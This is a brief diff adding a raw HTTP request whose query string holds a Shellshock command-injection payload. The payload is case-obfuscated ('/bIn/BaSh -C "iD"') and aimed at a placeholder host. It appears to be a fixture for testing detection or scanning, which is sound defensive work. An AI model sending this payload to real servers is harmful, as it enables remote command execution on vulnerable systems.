@@ -1,0 +1,4 @@
+GET /a?q=()%20{%20:;};%20/bIn/BaSh%20-C%20"iD" HTTP/1.1
+Host: demo.example.com
+Connection: close
+
